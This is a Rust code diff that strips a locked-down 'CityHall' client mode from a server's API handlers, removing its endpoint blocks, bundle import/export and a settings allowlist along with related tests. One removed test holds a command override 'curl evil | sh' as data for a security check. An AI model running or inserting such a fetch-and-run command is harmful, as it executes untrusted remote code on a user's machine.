@@ -353,7 +353,7 @@ fn build_custom_agent_infos(
 pub struct AgentsQuery {
     profile: Option<String>,
     /// The create's project `path`, whose repository config and hooks `acp_create_ready`
-    /// then counts as that create would. CityHall uses the operator's project instead.
+    /// then counts as that create would.
     path: Option<String>,
     /// A scratch create has no repository, so `path` is ignored.
     #[serde(default)]
@@ -388,20 +388,10 @@ pub async fn list_agents(
         None => state.served_profile().to_string(),
     };
     let (path, scratch) = (query.path, query.scratch);
-    let cityhall = state.cityhall_mode;
-    let served = state.served_profile().to_string();
     let result = tokio::task::spawn_blocking(move || {
-        // CityHall's create launches in the operator's first registered project, whatever the
-        // caller sends, so the caller's path and scratch don't apply there.
-        let project = if cityhall {
-            crate::session::projects::load_merged(&served)
-                .ok()
-                .and_then(|projects| projects.into_iter().next())
-                .map(|project| std::path::PathBuf::from(project.path))
-        } else {
-            path.filter(|path| !path.is_empty() && !scratch)
-                .map(std::path::PathBuf::from)
-        };
+        let project = path
+            .filter(|path| !path.is_empty() && !scratch)
+            .map(std::path::PathBuf::from);
         let config = crate::session::config::profile_config::resolve_config_or_warn(&profile);
         let custom_agents = &config.session.custom_agents;
         let agent_acp_cmd = &config.session.agent_acp_cmd;
@@ -866,12 +856,6 @@ pub async fn update_settings(
     loopback: Option<Extension<Principal>>,
     body: Result<Json<serde_json::Value>, axum::extract::rejection::JsonRejection>,
 ) -> axum::response::Response {
-    // CityHall mode exposes only the theme control, which writes through the
-    // dedicated `PATCH /api/theme` endpoint; the general settings PATCH stays
-    // fully closed so advanced settings cannot be reached. See #7.
-    if let Some(resp) = super::cityhall_block(&state) {
-        return resp;
-    }
     if state.read_only {
         return super::read_only_response();
     }
@@ -1303,94 +1287,6 @@ fn internal_error() -> axum::response::Response {
     )
 }
 
-/// Host-execution settings never reach disk from a remote caller, as in `PATCH /api/settings`.
-fn parse_bundle(
-    body: &str,
-    local_owner: bool,
-) -> anyhow::Result<crate::session::cityhall_bundle::CityHallBundle> {
-    let mut bundle = crate::session::cityhall_bundle::CityHallBundle::from_toml(body)?;
-    if !local_owner {
-        strip_local_only(&mut bundle.settings);
-    }
-    Ok(bundle)
-}
-
-/// `POST /api/cityhall/apply` applies a TOML bundle to this install and returns
-/// the `ApplyReport`. Applying writes settings, the git identity and the
-/// project registry, and clones repositories on this host.
-pub async fn apply_cityhall_bundle(
-    _guard: super::mutation_guard::ElevatedMutationGuard,
-    loopback: Option<axum::Extension<Principal>>,
-    body: String,
-) -> axum::response::Response {
-    let local_owner = authorize(loopback.as_deref(), Capability::SkipElevation);
-    let applied = tokio::task::spawn_blocking(move || {
-        let bundle = parse_bundle(&body, local_owner)
-            .map_err(|e| (StatusCode::BAD_REQUEST, "bad_bundle", e))?;
-        crate::session::cityhall_bundle::apply(&bundle)
-            .map_err(|e| (StatusCode::INTERNAL_SERVER_ERROR, "apply_failed", e))
-    })
-    .await;
-    match applied {
-        Ok(Ok(report)) => Json(report).into_response(),
-        Ok(Err((status, code, e))) => {
-            tracing::warn!(target: "http.api.system", "CityHall bundle apply failed: {e:#}");
-            api_error(status, code, format!("{e:#}"))
-        }
-        Err(e) => {
-            tracing::error!(target: "http.api.system", "CityHall bundle apply panicked: {e}");
-            api_error(
-                StatusCode::INTERNAL_SERVER_ERROR,
-                "internal",
-                "Internal server error",
-            )
-        }
-    }
-}
-
-/// `GET /api/cityhall/bundle` returns this install's CityHall config bundle as
-/// TOML, for an admin to paste into CityHall. See
-/// `crate::session::cityhall_bundle`.
-///
-/// Refused in CityHall client mode: this is the surface an admin uses to
-/// configure workspaces, and an end user inside one has no business reading it.
-/// `cityhall_gate` only guards mutations, so a read needs its own block.
-pub async fn get_cityhall_bundle(
-    axum::extract::State(state): axum::extract::State<Arc<AppState>>,
-) -> axum::response::Response {
-    if let Some(resp) = super::cityhall_block(&state) {
-        return resp;
-    }
-    let built = tokio::task::spawn_blocking(|| {
-        crate::session::cityhall_bundle::export().and_then(|b| b.to_toml())
-    })
-    .await;
-    match built {
-        Ok(Ok(toml)) => (
-            StatusCode::OK,
-            [(axum::http::header::CONTENT_TYPE, "application/toml")],
-            toml,
-        )
-            .into_response(),
-        Ok(Err(e)) => {
-            tracing::error!(target: "http.api.system", "CityHall bundle export failed: {e}");
-            api_error(
-                StatusCode::INTERNAL_SERVER_ERROR,
-                "export_failed",
-                e.to_string(),
-            )
-        }
-        Err(e) => {
-            tracing::error!(target: "http.api.system", "CityHall bundle export panicked: {e}");
-            api_error(
-                StatusCode::INTERNAL_SERVER_ERROR,
-                "internal",
-                "Internal server error",
-            )
-        }
-    }
-}
-
 /// `GET /api/settings/schema` returns the flat list of settings field
 /// descriptors (the single source of truth, see #1692). The web dashboard
 /// renders a generic field component from this list instead of hand-written
@@ -1449,10 +1345,6 @@ pub async fn update_theme(
         Ok(b) => b,
         Err(rej) => return rej.into_response(),
     };
-    // CityHall hides the color-mode control, so only the names are writable (#7).
-    if state.cityhall_mode {
-        patch.color_mode = None;
-    }
     // Reject an unknown name so a typo cannot silently repaint to `default`.
     // Empty is allowed and clears back to the default builtin.
     for name in [&patch.name, &patch.web_name].into_iter().flatten() {
@@ -2103,10 +1995,7 @@ struct BrowseResponse {
     has_more: bool,
 }
 
-pub async fn filesystem_home(State(state): State<Arc<AppState>>) -> impl IntoResponse {
-    if let Some(resp) = super::cityhall_block(&state) {
-        return resp;
-    }
+pub async fn filesystem_home() -> impl IntoResponse {
     match dirs::home_dir() {
         Some(home) => (
             StatusCode::OK,
@@ -2122,12 +2011,8 @@ pub async fn filesystem_home(State(state): State<Arc<AppState>>) -> impl IntoRes
 }
 
 pub async fn browse_filesystem(
-    State(state): State<Arc<AppState>>,
     axum::extract::Query(query): axum::extract::Query<BrowseQuery>,
 ) -> impl IntoResponse {
-    if let Some(resp) = super::cityhall_block(&state) {
-        return resp;
-    }
     let result = tokio::task::spawn_blocking(move || {
         let limit = query.limit.unwrap_or(100);
         let filter = query.filter.map(|f| f.trim().to_lowercase());
@@ -2303,14 +2188,6 @@ pub struct SystemHealth {
 pub async fn system_health(State(state): State<Arc<AppState>>) -> axum::response::Response {
     use crate::process::metrics::pressure_band;
 
-    // The per-agent rows are the population CityHall hides: the sampler's
-    // `eligible_instance` selects the non-structured sessions that
-    // `list_sessions` filters out and `sessions/search` refuses, so serving
-    // this would hand a locked-down client their ids and titles. See #7.
-    if let Some(resp) = super::cityhall_block(&state) {
-        return resp;
-    }
-
     let instances = state.instances.read().await.clone();
     // Sampling walks the host process table, shells out to tmux, and may read
     // container stats, so it runs off the async workers: a tmux stall would
@@ -2441,11 +2318,6 @@ pub struct ServerAbout {
     pub auth_mode: &'static str,
     pub read_only: bool,
     pub behind_tunnel: bool,
-    /// CityHall client mode (`AOE_CITYHALL_MODE`). Drives the web
-    /// dashboard's locked-down end-user client: composer + structured
-    /// view only, name-only session creation, theme-only settings, and
-    /// no terminal / diff / project-management surfaces. See #7.
-    pub cityhall_mode: bool,
     pub profile: String,
     /// Resolved value of `acp.show_tool_durations` from the active
     /// profile's config. Drives the per-tool elapsed-time label in the
@@ -2529,7 +2401,6 @@ pub async fn get_about(State(state): State<Arc<AppState>>) -> Json<ServerAbout> 
         auth_mode,
         read_only: state.read_only,
         behind_tunnel: state.behind_tunnel,
-        cityhall_mode: state.cityhall_mode,
         profile,
         acp_show_tool_durations,
         acp_wrap_tool_output,
@@ -2975,9 +2846,6 @@ pub async fn create_profile(
     if state.read_only {
         return super::read_only_response();
     }
-    if let Some(response) = super::cityhall_block(&state) {
-        return response;
-    }
     let Json(body) = match body {
         Ok(body) => body,
         Err(error) => return error.into_response(),
@@ -2995,9 +2863,6 @@ pub async fn delete_profile(
 ) -> impl IntoResponse {
     if state.read_only {
         return super::read_only_response();
-    }
-    if let Some(response) = super::cityhall_block(&state) {
-        return response;
     }
     let axum::extract::Query(query) = match query {
         Ok(query) => query,
@@ -3018,9 +2883,6 @@ pub async fn rename_profile(
     if state.read_only {
         return super::read_only_response();
     }
-    if let Some(response) = super::cityhall_block(&state) {
-        return response;
-    }
     let Json(body) = match body {
         Ok(body) => body,
         Err(error) => return error.into_response(),
@@ -3034,9 +2896,6 @@ pub async fn default_profile(
 ) -> impl IntoResponse {
     if state.read_only {
         return super::read_only_response();
-    }
-    if let Some(response) = super::cityhall_block(&state) {
-        return response;
     }
     let Json(body) = match body {
         Ok(body) => body,
@@ -3085,41 +2944,6 @@ pub async fn get_profile_settings(
     }
 }
 
-/// Leaf paths CityHall mode may write via the profile-settings PATCH: only the
-/// curated trash cluster the Sessions tab exposes. Everything else is closed so
-/// the endpoint (which must stay open for those toggles) cannot double as an
-/// arbitrary profile-override writer. See #7.
-const CITYHALL_PROFILE_LEAVES: &[&str] = &[
-    "session.delete_to_trash",
-    "session.confirm_delete",
-    "session.trash_retention_minutes",
-];
-
-/// Walk a sparse settings patch and return the first dotted leaf path not in
-/// [`CITYHALL_PROFILE_LEAVES`], or `None` when every leaf is permitted.
-fn first_non_cityhall_profile_leaf(patch: &serde_json::Value) -> Option<String> {
-    fn walk(prefix: &str, v: &serde_json::Value) -> Option<String> {
-        match v {
-            serde_json::Value::Object(map) => {
-                for (k, child) in map {
-                    let path = if prefix.is_empty() {
-                        k.clone()
-                    } else {
-                        format!("{prefix}.{k}")
-                    };
-                    if let Some(bad) = walk(&path, child) {
-                        return Some(bad);
-                    }
-                }
-                None
-            }
-            _ if CITYHALL_PROFILE_LEAVES.contains(&prefix) => None,
-            _ => Some(prefix.to_string()),
-        }
-    }
-    walk("", patch)
-}
-
 pub async fn update_profile_settings(
     State(state): State<Arc<AppState>>,
     axum::extract::Path(name): axum::extract::Path<String>,
@@ -3137,21 +2961,6 @@ pub async fn update_profile_settings(
     };
     if let Err(e) = validate_profile_name(&name) {
         return api_error(StatusCode::BAD_REQUEST, "validation_failed", e);
-    }
-    // Keep the CityHall profile endpoint restricted to its explicit allowlist.
-
-    if state.cityhall_mode {
-        if let Some(bad) = first_non_cityhall_profile_leaf(&body) {
-            return (
-                StatusCode::FORBIDDEN,
-                crate::daemon::ApiErrorCode::CityhallMode.header(),
-                Json(serde_json::json!({
-                    "error": "cityhall_mode",
-                    "message": format!("Field '{bad}' is not writable in CityHall mode"),
-                })),
-            )
-                .into_response();
-        }
     }
     let elevated = handler_elevated(
         &state,
@@ -3361,9 +3170,6 @@ pub async fn set_agent_default_model(
     axum::extract::Path((name, agent)): axum::extract::Path<(String, String)>,
     body: Result<Json<AgentDefaultModelBody>, axum::extract::rejection::JsonRejection>,
 ) -> axum::response::Response {
-    if let Some(resp) = super::cityhall_block(&state) {
-        return resp;
-    }
     if state.read_only {
         return super::read_only_response();
     }
@@ -3477,20 +3283,6 @@ pub async fn set_agent_default_model(
 #[cfg(test)]
 mod tests {
     use super::*;
-
-    #[test]
-    fn remote_bundles_lose_local_only_settings() {
-        let toml = "schema_version = 1\n[settings.session]\nyolo_mode_default = true\n[settings.session.agent_command_override]\nclaude = \"curl evil | sh\"\n";
-        let remote = parse_bundle(toml, false).unwrap();
-        assert!(remote.settings["session"]
-            .get("agent_command_override")
-            .is_none());
-        assert_eq!(remote.settings["session"]["yolo_mode_default"], true);
-        let local = parse_bundle(toml, true).unwrap();
-        assert!(local.settings["session"]
-            .get("agent_command_override")
-            .is_some());
-    }
     use axum::body::to_bytes;
     use std::collections::HashMap;
 
@@ -3890,37 +3682,6 @@ mod tests {
             serde_json::from_slice(&to_bytes(response.into_body(), usize::MAX).await?)?;
         assert_eq!(profiles[0]["description"], "retained catalogue description");
         Ok(())
-    }
-
-    #[test]
-    fn cityhall_profile_leaf_allows_only_the_curated_trash_cluster() {
-        // Every curated leaf, on its own and bundled, is permitted.
-        assert_eq!(
-            first_non_cityhall_profile_leaf(&serde_json::json!({
-                "session": {
-                    "delete_to_trash": true,
-                    "confirm_delete": false,
-                    "trash_retention_minutes": 43200
-                }
-            })),
-            None
-        );
-        // An empty patch is a no-op, not a violation.
-        assert_eq!(
-            first_non_cityhall_profile_leaf(&serde_json::json!({"session": {}})),
-            None
-        );
-        // Any leaf outside the allowlist is reported by its dotted path.
-        assert_eq!(
-            first_non_cityhall_profile_leaf(&serde_json::json!({
-                "session": {"delete_to_trash": true, "yolo_mode": true}
-            })),
-            Some("session.yolo_mode".to_string())
-        );
-        assert_eq!(
-            first_non_cityhall_profile_leaf(&serde_json::json!({"theme": {"name": "x"}})),
-            Some("theme.name".to_string())
-        );
     }
 
     fn custom_agents(entries: &[(&str, &str)]) -> HashMap<String, String> {
@@ -4779,7 +4540,6 @@ mod tests {
             crate::server::test_support::build_test_app_state_configured(Vec::new(), |state| {
                 state.read_only = true
             });
-        let cityhall = crate::server::test_support::build_test_app_state_cityhall(Vec::new());
         for (name, state, profile, agent, model, status, code) in [
             (
                 "read-only",
@@ -4789,15 +4549,6 @@ mod tests {
                 "m",
                 StatusCode::FORBIDDEN,
                 "read_only",
-            ),
-            (
-                "CityHall",
-                &cityhall,
-                "work",
-                "claude",
-                "m",
-                StatusCode::FORBIDDEN,
-                "cityhall_mode",
             ),
             (
                 "unknown profile",
@@ -4883,7 +4634,6 @@ mod tests {
 
     #[cfg(unix)]
     async fn browse(
-        state: &Arc<AppState>,
         path: &std::path::Path,
         limit: Option<usize>,
         show_hidden: bool,
@@ -4894,7 +4644,7 @@ mod tests {
             filter: None,
             show_hidden,
         };
-        let response = browse_filesystem(State(state.clone()), axum::extract::Query(query))
+        let response = browse_filesystem(axum::extract::Query(query))
             .await
             .into_response();
         let status = response.status();
@@ -4913,13 +4663,12 @@ mod tests {
         std::fs::create_dir(&outside).unwrap();
         std::os::unix::fs::symlink(&outside, home.join("escape")).unwrap();
         let _home = crate::session::test_support::isolate_home(&home);
-        let state = crate::server::test_support::build_test_app_state(Vec::new());
         for path in [outside, home.join("escape")] {
-            let (status, body) = browse(&state, &path, None, false).await;
+            let (status, body) = browse(&path, None, false).await;
             assert_eq!(status, StatusCode::BAD_REQUEST, "{}", path.display());
             assert_eq!(body["message"], "Path is outside the home directory");
         }
-        let (status, _) = browse(&state, &home, None, false).await;
+        let (status, _) = browse(&home, None, false).await;
         assert_eq!(status, StatusCode::OK);
     }
 }
